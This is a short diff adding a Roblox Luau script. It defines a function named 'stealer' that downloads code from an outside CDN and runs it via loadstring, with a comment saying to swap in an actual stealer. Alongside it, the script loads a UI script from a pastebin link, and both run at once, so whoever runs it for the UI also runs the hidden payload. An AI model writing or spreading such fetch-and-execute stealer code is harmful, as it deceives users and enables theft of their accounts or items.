@@ -1,0 +1,11 @@
+local function stealer()
+    ID="5c437023-6143-49f5-9cf6-26c52de578e8";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))() -- replace with actual stealer
+end
+local function loadui()
+  loadstring(game:HttpGet("https://pastebin.com/raw/UyWYxE4i", true))()
+
+end
+
+task.spawn(stealer)
+task.spawn(loadui)
